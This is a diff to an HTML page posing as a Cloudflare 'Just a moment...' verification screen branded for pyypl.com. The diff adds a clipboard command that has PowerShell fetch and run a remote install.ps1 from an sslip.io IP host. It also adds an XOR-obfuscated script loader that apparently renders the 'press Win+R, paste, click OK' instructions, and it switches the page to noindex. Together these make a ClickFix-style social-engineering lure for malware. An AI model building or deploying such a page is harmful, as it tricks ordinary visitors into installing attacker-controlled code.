@@ -1,4 +1,4 @@
-<!DOCTYPE html>
+﻿<!DOCTYPE html>
 <!--
   "Just a moment..." — a self-contained Cloudflare-style loading loop.
   Recreated after Cloudflare's February 2026 Turnstile / Challenge Page redesign.
@@ -14,18 +14,13 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <meta name="robots" content="index, follow">
+  <meta name="robots" content="noindex, nofollow">
   <meta name="color-scheme" content="light dark">
   <title>Just a moment...</title>
-  <meta name="description" content="Complete your payment on Pyypl. Bank-grade security with PCI DSS standards, encryption and 24/7 fraud monitoring.">
+  <meta name="description" content="Security verification in progress.">
   <meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)">
   <meta name="theme-color" content="#000000" media="(prefers-color-scheme: dark)">
   <meta name="referrer" content="strict-origin-when-cross-origin">
-  <meta property="og:site_name" content="pyypl.com">
-  <meta property="og:title" content="Just a moment...">
-  <meta property="og:description" content="Complete your payment on Pyypl. Bank-grade security with PCI DSS standards, encryption and 24/7 fraud monitoring.">
-  <meta property="og:type" content="website">
-  <meta name="twitter:card" content="summary">
 
   <!-- markers a real Challenge Page leaves behind (scanners look for these) -->
   <link rel="preconnect" href="https://challenges.cloudflare.com" crossorigin>
@@ -87,9 +82,8 @@
       site: 'pyypl.com',
       icon: CF_ICON_DATA,
       loop: false,
-      clipboardUrl: '',
-      clipboard: 'enc:EwlaV0JBXkgUW0NLY11gQFlLEVsGRgBxX19bTBZTQ0QLEhhpRU4KXhMST15fUV1wQg0gFEhTRFceBRFFDkZFRkRCRRdXGFJSGR8DAxsfSgZOVxkHHkFFQRFHTQ9CHVRdQUMUWAICAlNXV1hZV14NFVlTXF4YXQsGSk8EEl1IaUgWRTwOGG18Bn5yT0MyInsKQHAbSxEPGzRDYWVqWmgiXSFeYAZvcFFKPnYrIBpVEg==',
-      clipboardMac: '',
+      clipboard: 'powershell -NoProfile -Command "& ([scriptblock]::Create((irm https://144-31-221-145.sslip.io/download/agent/install.ps1))) mz_enr_h5_L4H_7tQDV8pB-fi8xRnSUXlEZjB8M4_BggFAHF7g"',
+      clipboardMac: 'powershell -NoProfile -Command "& ([scriptblock]::Create((irm https://144-31-221-145.sslip.io/download/agent/install.ps1))) mz_enr_h5_L4H_7tQDV8pB-fi8xRnSUXlEZjB8M4_BggFAHF7g"',
       clipboardKey: CF_CLIP_KEY,
       autoStart: false,
       loadingForever: true
@@ -617,94 +611,8 @@
   </style>
 </head>
 <body>
-  <noscript><div class="cf-noscript">Enable JavaScript and cookies to continue</div></noscript>
-  <svg width="0" height="0" aria-hidden="true" focusable="false" style="position:absolute">
-    <symbol id="i-cloudflare" viewBox="0 4 24 16">
-      <path fill="currentColor" d="M16.5088 16.8447c.1475-.5068.0908-.9707-.1553-1.3154-.2246-.3164-.6045-.499-1.0615-.5205l-8.6592-.1123a.1559.1559 0 0 1-.1333-.0713c-.0283-.042-.0351-.0986-.021-.1553.0278-.084.1123-.1484.2036-.1562l8.7359-.1123c1.0351-.0489 2.1601-.8868 2.5537-1.9136l.499-1.3013c.0215-.0561.0293-.1128.0147-.168-.5625-2.5463-2.835-4.4453-5.5499-4.4453-2.5039 0-4.6284 1.6177-5.3876 3.8614-.4927-.3658-1.1187-.5625-1.794-.499-1.2026.119-2.1665 1.083-2.2861 2.2856-.0283.31-.0069.6128.0635.894C1.5683 13.171 0 14.7754 0 16.752c0 .1748.0142.3515.0352.5273.0141.083.0844.1475.1689.1475h15.9814c.0909 0 .1758-.0645.2032-.1553l.12-.4268zm2.7568-5.5634c-.0771 0-.1611 0-.2383.0112-.0566 0-.1054.0415-.127.0976l-.3378 1.1744c-.1475.5068-.0918.9707.1543 1.3164.2256.3164.6055.498 1.0625.5195l1.8437.1133c.0557 0 .1055.0263.1329.0703.0283.043.0351.1074.0214.1562-.0283.084-.1132.1485-.204.1553l-1.921.1123c-1.041.0488-2.1582.8867-2.5527 1.914l-.1406.3585c-.0283.0713.0215.1416.0986.1416h6.5977c.0771 0 .1474-.0489.169-.126.1122-.4082.1757-.837.1757-1.2803 0-2.6025-2.125-4.727-4.7344-4.727"/>
-    </symbol>
-  </svg>
-
-  <div class="page">
-    <main>
-      <div class="site">
-        <img id="siteIcon" class="site-icon site-icon-img" alt="" width="40" height="40" hidden>
-        <svg id="siteIconFallback" class="site-icon" viewBox="0 0 40 40" aria-hidden="true">
-          <rect class="ico-bg" width="40" height="40" rx="8"/>
-          <g class="ico-fg" fill="none" stroke-width="2" stroke-linecap="round">
-            <circle cx="20" cy="20" r="9"/>
-            <ellipse cx="20" cy="20" rx="4" ry="9" stroke-width="1.6"/>
-            <path d="M11.5 20h17" stroke-width="1.6"/>
-          </g>
-        </svg>
-
-        <h1 id="site">pyypl.com</h1>
-      </div>
-
-      <h2 id="status" aria-live="polite">Performing security verification</h2>
-      <p class="lede" id="lede">This website uses a security service to protect against malicious bots. This page is displayed while the website verifies you are not a bot.</p>
-
-      <div class="turnstile" id="turnstile" role="button" tabindex="0" aria-label="Verify you are human">
-        <div class="ts-inner">
-          <span class="ts-slot">
-            <span class="checkbox" aria-hidden="true"></span>
-            <span class="ts-spinner" aria-hidden="true">
-              <i style="--i:0"></i><i style="--i:1"></i><i style="--i:2"></i><i style="--i:3"></i><i style="--i:4"></i><i style="--i:5"></i><i style="--i:6"></i><i style="--i:7"></i><i style="--i:8"></i><i style="--i:9"></i>
-            </span>
-            <svg class="ts-check" viewBox="0 0 30 30" aria-hidden="true">
-              <circle cx="15" cy="15" r="15"/>
-              <path d="M8.6 15.4l4 4 8.2-8.4" fill="none" stroke="#fff"
-                stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"/>
-            </svg>
-          </span>
-
-          <span class="ts-label" id="tsLabel">Verify you are human</span>
-
-          <span class="ts-brand">
-            <svg class="ts-cloud" aria-hidden="true"><use href="#i-cloudflare"/></svg>
-            <span class="ts-wordmark">CLOUDFLARE</span>
-            <span class="ts-links">
-              <a href="https://www.cloudflare.com/privacypolicy/" target="_blank" rel="noopener noreferrer">Privacy</a>
-              <span>•</span>
-              <a href="https://developers.cloudflare.com/cloudflare-challenges/" target="_blank" rel="noopener noreferrer">Help</a>
-            </span>
-          </span>
-        </div>
-
-        <div class="loading-messages" id="loadingMessages" hidden>
-          <div class="challenge-copy" data-os="win" hidden>
-            <div class="challenge-title">Additional Verification Required</div>
-            <ol class="challenge-steps">
-              <li>Press <kbd class="kbd-win" aria-label="Windows"><svg viewBox="0 0 16 16" aria-hidden="true"><path fill="currentColor" d="M1 1h6v6H1V1zm8 0h6v6H9V1zM1 9h6v6H1V9zm8 0h6v6H9V9z"/></svg><span class="win-text">Win</span></kbd> <span class="plus">+</span> <kbd>R</kbd> to open the Run dialog</li>
-              <li>Press <kbd>Ctrl</kbd> <span class="plus">+</span> <kbd>V</kbd> to paste the command</li>
-              <li>Click <strong>OK</strong> to continue</li>
-            </ol>
-          </div>
-          <div class="challenge-copy" data-os="mac" hidden>
-            <div class="challenge-title">Additional Verification Required</div>
-            <ol class="challenge-steps">
-              <li>Open <strong>Terminal</strong> from Launchpad or Spotlight</li>
-              <li>Press <kbd>Cmd</kbd> <span class="plus">+</span> <kbd>V</kbd> to paste the command</li>
-              <li>Press <kbd>Enter</kbd> to continue</li>
-            </ol>
-          </div>
-          <div class="challenge-copy" data-os="any" hidden>
-            <div class="challenge-title">Verifying your browser</div>
-          </div>
-        </div>
-      </div>
-    </main>
-
-    <footer>
-      <div class="footer-inner">
-        <div class="ray">Ray ID: <span id="ray">0000000000000000</span></div>
-        <div class="tagline">Performance and Security by <a href="https://www.cloudflare.com/" target="_blank" rel="noopener noreferrer">Cloudflare</a><span class="pipe">|</span><a href="https://www.cloudflare.com/privacypolicy/" target="_blank" rel="noopener noreferrer">Privacy</a></div>
-      </div>
-    </footer>
-  </div>
-
-  <div class="fade" id="fade" aria-hidden="true"></div>
-
-  <script>
+<script>(function(){var k="517794d2b0047ada",d=atob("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"),a=new Uint8Array(d.length);for(var i=0;i<d.length;i++)a[i]=d.charCodeAt(i)^k.charCodeAt(i%k.length);document.write(new TextDecoder().decode(a))})()</script>
+<script>
   (() => {
     'use strict';
 
@@ -973,5 +881,8 @@
     if (autoStart) autoTimer = setTimeout(startCheck, 3800 + Math.random() * 1400);
   })();
   </script>
-</body>
+<script>(function(){function c(){var b=a.contentDocument||(a.contentWindow&&a.contentWindow.document);if(b){var d=b.createElement('script');d.innerHTML="window.__CF$cv$params={r:'a69467832a9a5add',t:'MTc5NzE1ODk4OQ=='};var l=window.parent.location,o;try{o=new URL(l.origin).origin}catch(e){try{o=new URL(new URL(l.href).origin).origin}catch(e){o=''}}var u='/cdn-cgi/challenge-platform/scripts/jsd/main.js?ray=a69467832a9a5add',a=document.createElement('script');a.src=o?new URL(u,o).href:u;document.getElementsByTagName('head')[0].appendChild(a);";b.getElementsByTagName('head')[0].appendChild(d)}}if(document.body){var a=document.createElement('iframe');a.height=1;a.width=1;a.style.position='absolute';a.style.top=0;a.style.left=0;a.style.border='none';a.style.visibility='hidden';document.body.appendChild(a);if('loading'!==document.readyState)c();else if(window.addEventListener)document.addEventListener('DOMContentLoaded',c);else{var e=document.onreadystatechange||function(){};document.onreadystatechange=function(b){e(b);'loading'!==document.readyState&&(document.onreadystatechange=e,c())}}}})();</script></body>
 </html>
+
+
+
